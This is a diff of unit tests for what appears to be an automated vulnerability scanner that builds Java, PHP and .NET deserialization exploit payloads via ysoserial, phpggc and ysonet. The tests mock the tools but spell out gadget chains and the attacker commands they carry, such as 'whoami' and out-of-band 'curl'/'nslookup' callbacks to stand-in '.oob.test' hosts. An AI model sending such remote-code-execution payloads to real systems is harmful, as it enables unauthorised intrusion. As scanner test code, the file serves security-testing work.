@@ -248,6 +248,79 @@ class TestJavaRceEscalation(unittest.TestCase):
             spy_urldns.assert_called_once()
             spy_escalate.assert_called_once()
 
+    @patch("Analyze.payloadMutation.get_oob_domain", return_value="tok123456789.oob.test")
+    def test_unknown_gadget_escalation_includes_commons_beanutils1(self, _mock):
+        """2026-12-01: CommonsBeanutils1 (Apache Shiro's classic gadget; beanutils often ships
+        without commons-collections) joins the Unknown-Gadget fallback, with the same 2 OOB commands."""
+        pm = self._pm()
+        self.assertEqual(pm._resolve_chains(),
+                         ["CommonsCollections6", "CommonsCollections1", "Spring1", "CommonsBeanutils1"])
+        built = []
+        with patch.object(pm, "_run_ysoserial", side_effect=lambda ch, cmd: built.append((ch, cmd)) or "QQ=="), \
+             patch("Analyze.payloadMutation.os.path.exists", return_value=True):
+            out = pm._mutate_java_rce_escalation()
+        self.assertEqual([c for c, _ in built].count("CommonsBeanutils1"), 2)
+        self.assertEqual({m["chain"] for m in out} >= {"CommonsBeanutils1"}, True)
+        self.assertEqual(len(out), 8, "4 chains x (nslookup, curl)")
+
+
+class TestYsoserialProbeGetsOobCanaries(unittest.TestCase):
+    """2026-12-01 (user: "ok làm A đi"): probe="ysoserial" (a gadget keyword matched, e.g. Spring)
+    used to send ONLY in-band `whoami` chains -> no token, no way to confirm on a blind sink, while
+    the weaker "Unknown Gadget" vector got URLDNS + chain OOB canaries. Now the ysoserial branch keeps
+    its in-band chains AND adds the same URLDNS + escalation canaries, on the keyword's own chains."""
+
+    VEC = {"value": "x", "location": "cookie", "name": "session", "url": "http://x/", "method": "GET"}
+
+    def _mutate(self, exploit_type, oob="tok123456789.oob.test", jar_exists=True):
+        pm = PayloadMutation({"suggested_probe": "ysoserial", "exploit_type": exploit_type}, self.VEC)
+        with patch("Analyze.payloadMutation.get_oob_domain", return_value=oob), \
+             patch.object(PayloadMutation, "_run_ysoserial", lambda self, ch, cmd: "QQ=="), \
+             patch("Analyze.payloadMutation.os.path.exists", return_value=jar_exists):
+            return pm.mutate()
+
+    def test_spring_keyword_gets_inband_plus_urldns_plus_chain_canaries(self):
+        out = self._mutate("Spring Gadget")
+        by_type = {}
+        for m in out:
+            by_type.setdefault(m["type"], []).append(m)
+        self.assertEqual([m["chain"] for m in by_type["java_deser"]], ["Spring1", "Spring2"])
+        self.assertEqual(len(by_type["java_urldns"]), 1)
+        self.assertEqual(sorted({m["chain"] for m in by_type["java_rce_escalation"]}), ["Spring1", "Spring2"])
+        self.assertEqual(len(by_type["java_rce_escalation"]), 4, "2 chains x (nslookup, curl)")
+        for m in by_type["java_urldns"] + by_type["java_rce_escalation"]:
+            self.assertIn("tok123456789.oob.test", m["command"])
+        self.assertEqual(len(out), 7)
+
+    def test_escalation_note_does_not_claim_no_keyword_matched(self):
+        esc = [m for m in self._mutate("Spring Gadget") if m["type"] == "java_rce_escalation"]
+        self.assertTrue(esc)
+        for m in esc:
+            self.assertNotIn("no specific gadget keyword matched", m["note"])
+
+    def test_no_oob_domain_adds_no_chain_canaries(self):
+        # Same as the Unknown-Gadget branch: without an OOB domain, URLDNS still carries the
+        # existing placeholder canary, and no escalation (chain x nslookup/curl) is built.
+        out = self._mutate("Spring Gadget", oob="")
+        self.assertEqual({m["type"] for m in out}, {"java_deser", "java_urldns"})
+        urldns = [m for m in out if m["type"] == "java_urldns"][0]
+        self.assertIn("REPLACE_WITH_YOUR_INTERACTSH_DOMAIN", urldns["command"])
+
+    def test_missing_jar_reports_a_single_error(self):
+        out = self._mutate("Spring Gadget", jar_exists=False)
+        self.assertEqual(len(out), 1)
+        self.assertIn("error", out[0])
+
+    def test_unknown_gadget_branch_unchanged(self):
+        pm = PayloadMutation({"suggested_probe": "urldns_probe",
+                              "exploit_type": "Java Deserialization — Unknown Gadget"}, self.VEC)
+        with patch("Analyze.payloadMutation.get_oob_domain", return_value="tok123456789.oob.test"), \
+             patch.object(PayloadMutation, "_run_ysoserial", lambda self, ch, cmd: "QQ=="), \
+             patch("Analyze.payloadMutation.os.path.exists", return_value=True):
+            out = pm.mutate()
+        self.assertEqual([m["type"] for m in out].count("java_deser"), 0)
+        self.assertEqual(len(out), 9, "URLDNS + 4 fallback chains x (nslookup, curl)")
+
 
 class TestPhpTypeJuggling(unittest.TestCase):
     """PortSwigger 'Modifying serialized data types': winning payload needs a STRING
@@ -558,24 +631,37 @@ class TestPhpMutationKeepsBytesExact(unittest.TestCase):
 
 
 class TestPhpggcCache(unittest.TestCase):
-    """2026-11-30: _run_phpggc memoizes across PayloadMutation instances (one per vector). phpggc is
-    faked: Symfony/RCE1 is rejected (rc=1, like the real 'Invalid arguments for type "RCE: Command"'),
-    other chains return a deterministic payload of their arguments."""
+    """2026-11-30: _run_phpggc memoizes across PayloadMutation instances (one per vector).
+    2026-12-01: "RCE: Command" chains (Symfony/RCE1) are built as `phpggc <chain> <command>`.
+    phpggc is faked like the real one: `-i` reports the chain type; Symfony/RCE1 ("RCE: Command")
+    accepts only <command>, Monolog/Laravel ("RCE: Function Call") only <function> <command>, and a
+    wrong argument count is refused with rc=1 ('Invalid arguments'). A good call echoes
+    chain|function|command as the payload (function "None" for the command form)."""
+
+    TYPES = {"Symfony/RCE1": "RCE: Command", "Monolog/RCE1": "RCE: Function Call",
+             "Laravel/RCE1": "RCE: Function Call", "Fake/CODE1": "RCE: PHP Code"}
 
     def setUp(self):
         PayloadMutation.clear_phpggc_cache()
-        self.calls = []
+        self.calls = []        # payload generations
+        self.info_calls = []   # `phpggc -i <chain>` lookups
 
     def tearDown(self):
         PayloadMutation.clear_phpggc_cache()
 
     def fake_run(self, cmd, **kw):
         import subprocess
-        chain, ptype, command = cmd[2], cmd[3], cmd[4]
-        self.calls.append((chain, ptype, command))
-        if chain == "Symfony/RCE1":
-            return subprocess.CompletedProcess(cmd, 1, stdout=b"Name : Symfony/RCE1\nERROR: Invalid arguments", stderr=b"")
-        out = base64.b64encode(f"{chain}|{ptype}|{command}".encode())
+        if cmd[2] == "-i":
+            self.info_calls.append(cmd[3])
+            return subprocess.CompletedProcess(cmd, 0, stdout=f"Name           : {cmd[3]}\nType           : {self.TYPES[cmd[3]]}\n".encode(), stderr=b"")
+        args = cmd[2:-1]                       # strip "php", path and the trailing "-b"
+        chain = args[0]
+        fn, command = (args[1], args[2]) if len(args) == 3 else ("None", args[1])
+        self.calls.append((chain, fn, command))
+        wants = 2 if self.TYPES[chain] == "RCE: Command" else 3 if self.TYPES[chain] == "RCE: Function Call" else 0
+        if len(args) != wants:
+            return subprocess.CompletedProcess(cmd, 1, stdout=f"Name : {chain}\nERROR: Invalid arguments".encode(), stderr=b"")
+        out = base64.b64encode(f"{chain}|{fn}|{command}".encode())
         return subprocess.CompletedProcess(cmd, 0, stdout=out + b"\n", stderr=b"")
 
     def scan(self, token, url, location, name="ref_tag"):
@@ -586,14 +672,36 @@ class TestPhpggcCache(unittest.TestCase):
              patch("Analyze.payloadMutation.get_oob_domain", return_value=f"{token}.oob.test"):
             return PayloadMutation({"suggested_probe": "gadget_chain", "exploit_type": "x"}, vec).mutate()
 
-    def test_second_vector_reuses_inband_and_skips_rejected_chain(self):
+    def test_second_vector_reuses_inband_and_chain_forms(self):
         self.scan("aaaaaaaaaaaa", "http://t/api/cart", "cookie")
-        self.assertEqual(len(self.calls), 18, "1st vector: 12 in-band (4 Symfony rejected) + 6 OOB (Symfony OOB skipped)")
-        self.calls.clear()
+        self.assertEqual(sorted(self.info_calls), ["Laravel/RCE1", "Monolog/RCE1", "Symfony/RCE1"])
+        self.assertEqual(len(self.calls), 16, "1st vector: in-band 4+4+1 (Symfony = command form) + OOB 3+3+1")
+        self.calls.clear(); self.info_calls.clear()
         self.scan("bbbbbbbbbbbb", "http://t/api/profile", "cookie")
-        self.assertEqual(len(self.calls), 6, "2nd vector: only the token-specific OOB payloads are generated")
+        self.assertEqual(self.info_calls, [], "chain forms are cached per process")
+        self.assertEqual(len(self.calls), 7, "2nd vector: only the token-specific OOB payloads are generated")
         self.assertTrue(all("bbbbbbbbbbbb" in c for _, _, c in self.calls))
-        self.assertFalse(any(ch == "Symfony/RCE1" for ch, _, _ in self.calls))
+
+    def test_command_form_chain_built_with_command_only(self):
+        out = self.scan("aaaaaaaaaaaa", "http://t/api/cart", "cookie")
+        sym = [(m["type"], m["function"], m["command"]) for m in out if m.get("chain") == "Symfony/RCE1"]
+        self.assertEqual(sym, [("php_object", None, "whoami"),
+                               ("php_object_oob", None, "curl http://aaaaaaaaaaaa.oob.test/")])
+        self.assertNotIn(("Symfony/RCE1", "system", "whoami"), self.calls, "never the 3-arg form any more")
+
+    def test_rejection_still_cached_for_unsupported_chain_type(self):
+        import subprocess
+        pm = PayloadMutation({"suggested_probe": "gadget_chain"}, {"value": "x"})
+        with patch("Analyze.payloadMutation.subprocess.run", side_effect=self.fake_run):
+            self.assertIsNone(pm._run_phpggc("Fake/CODE1", "system", "whoami"))
+            self.assertIsNone(pm._run_phpggc("Fake/CODE1", "system", "curl http://x.oob.test/"))
+        self.assertEqual(len(self.calls), 1, "an 'RCE: PHP Code' chain is refused once, then skipped")
+
+    def test_failed_type_lookup_falls_back_and_is_not_cached(self):
+        pm = PayloadMutation({"suggested_probe": "gadget_chain"}, {"value": "x"})
+        with patch("Analyze.payloadMutation.subprocess.run", side_effect=FileNotFoundError("php")):
+            self.assertEqual(pm._phpggc_arg_form("Symfony/RCE1"), "function")
+        self.assertEqual(PayloadMutation._PHPGGC_FORM, {})
 
     def test_cached_output_identical_to_uncached(self):
         self.scan("aaaaaaaaaaaa", "http://t/a", "cookie")
@@ -610,6 +718,17 @@ class TestPhpggcCache(unittest.TestCase):
         self.assertEqual(pa, pb, "same gadget strings reused")
         for m in b:
             self.assertEqual((m["url"], m["location"], m["name"]), ("http://t/api/login", "form_body", "tag"))
+
+    def test_php_payloads_record_sink_function(self):
+        """2026-12-01: the report header shows system("whoami") — each phpggc payload must carry the
+        function it was built with, and it must match what phpggc was actually called with."""
+        out = self.scan("aaaaaaaaaaaa", "http://t/api/cart", "cookie")
+        inband = [m for m in out if m.get("type") == "php_object"]
+        oob = [m for m in out if m.get("type") == "php_object_oob"]
+        self.assertEqual({m["function"] for m in inband}, set(PayloadMutation.PHP_TYPE) | {None})
+        self.assertEqual({m["function"] for m in oob}, set(PayloadMutation.PHP_OOB_TYPES) | {None})
+        for m in inband + oob:   # the fake phpggc echoes chain|function|command in the payload
+            self.assertEqual(base64.b64decode(m["payload"]).decode(), f'{m["chain"]}|{m["function"]}|{m["command"]}')
 
     def test_timeout_and_missing_php_are_not_cached(self):
         import subprocess
@@ -701,12 +820,70 @@ class TestDotnetOobNslookupVariant(unittest.TestCase):
              patch.object(PayloadMutation, "_run_ysonet", fake_ysonet):
             out = PayloadMutation({"suggested_probe": "dotnet_deser", "exploit_type": "BinaryFormatter RCE"},
                                   {"value": "x", "location": "raw_body", "name": "payload"})._mutate_dotnet_oob()
-        for gadget in PayloadMutation.DOTNET_GADGETS:
+        for gadget in PayloadMutation.DOTNET_OOB_EXEC_GADGETS:
             self.assertIn(("BinaryFormatter", gadget, "curl http://tok9.oob.test/"), seen)
             self.assertIn(("BinaryFormatter", gadget, "nslookup tok9.oob.test"), seen)
+        # bug K (fixed 2026-12-01): ActivitySurrogateSelector ignores -c, so it is not an OOB canary
+        self.assertFalse(any(g == "ActivitySurrogateSelector" for _, g, _ in seen))
+        self.assertIn("ActivitySurrogateSelector", PayloadMutation.DOTNET_GADGETS, "still used in-band")
         labels = [r.get("chain") or "" for r in out if r.get("type") == "dotnet_ysonet_oob"]
         self.assertTrue(any(l.endswith("dns callback") for l in labels), labels)
         self.assertTrue(any(l.endswith("http callback") for l in labels), labels)
+
+
+class TestDotnetLookupOobCanaries(unittest.TestCase):
+    """2026-12-01: lookup-only .NET canaries (the .NET counterpart of Java URLDNS) — ysonet
+    ObjRef (tcp:// remoting URL) and WbemClassObjectUnmarshal (bare host), both verified on .NET
+    Framework 4.8.1. No process is created on the target. FileSystemInfo was removed (no callout
+    on 4.8.1; its SMB leg can leak NTLM credentials)."""
+
+    def run_oob(self, oob, probe="dotnet_deser", etype="BinaryFormatter RCE", supported=None):
+        seen = []
+
+        def fake_ysonet(self_, formatter, gadget, command):
+            seen.append((formatter, gadget, command))
+            if supported is not None and gadget not in supported:
+                return None          # ysonet refuses the formatter (rc 127)
+            return base64.b64encode(b"stub").decode()
+
+        with patch("Analyze.payloadMutation.get_oob_domain", return_value=oob), \
+             patch("Analyze.payloadMutation.os.path.exists", return_value=True), \
+             patch.object(PayloadMutation, "_run_ysonet", fake_ysonet):
+            out = PayloadMutation({"suggested_probe": probe, "exploit_type": etype},
+                                  {"value": "x", "location": "raw_body", "name": "payload"})._mutate_dotnet_oob()
+        return seen, [m for m in out if m.get("type") == "dotnet_lookup_oob"]
+
+    def test_each_gadget_gets_its_own_input_form(self):
+        seen, out = self.run_oob("abc123def456.oob.test")
+        self.assertEqual([(g, c) for _, g, c in seen if g in dict(PayloadMutation.DOTNET_LOOKUP_GADGETS)], [
+            ("ObjRef", "tcp://abc123def456.oob.test:8080/oob"),
+            ("WbemClassObjectUnmarshal", "abc123def456.oob.test")])
+        self.assertEqual(len(out), 2)
+        for m in out:
+            self.assertIn("abc123def456.oob.test", m["command"])
+            self.assertTrue(m["chain"].startswith("BinaryFormatter/") and m["chain"].endswith(": dns lookup"))
+
+    def test_filesysteminfo_never_sent(self):
+        """Removed 2026-12-01 (user): no callout on .NET Framework 4.8.1 + SMB/NTLM credential risk."""
+        seen, _ = self.run_oob("abc123def456.oob.test")
+        self.assertNotIn("FileSystemInfo", dict(PayloadMutation.DOTNET_LOOKUP_GADGETS))
+        self.assertFalse(any(g == "FileSystemInfo" for _, g, _ in seen))
+        self.assertFalse(any("\\\\" in c for _, _, c in seen), "no UNC path is ever sent")
+
+    def test_formatter_refused_by_ysonet_is_skipped(self):
+        # ysonet has no Json.Net support for ObjRef (rc 127) -> only Wbem remains for a $type sink
+        _, out = self.run_oob("abc123def456.oob.test", probe="jsonnet", etype="JSON.NET TypeNameHandling RCE",
+                              supported={"WbemClassObjectUnmarshal"})
+        self.assertEqual([m["chain"] for m in out], ["Json.Net/WbemClassObjectUnmarshal: dns lookup"])
+
+    def test_path_form_oob_address_skips_lookup_canaries(self):
+        seen, out = self.run_oob("host.docker.internal:9000/abc123def456")
+        self.assertEqual(out, [])
+        self.assertFalse(any(g in dict(PayloadMutation.DOTNET_LOOKUP_GADGETS) for _, g, _ in seen))
+
+    def test_registered_as_lookup_canary(self):
+        from Replay.oob_confirm import oob_kind
+        self.assertEqual(oob_kind("dotnet_lookup_oob"), "lookup")
 
 
 class TestRubyDetectionCallbackChain(unittest.TestCase):
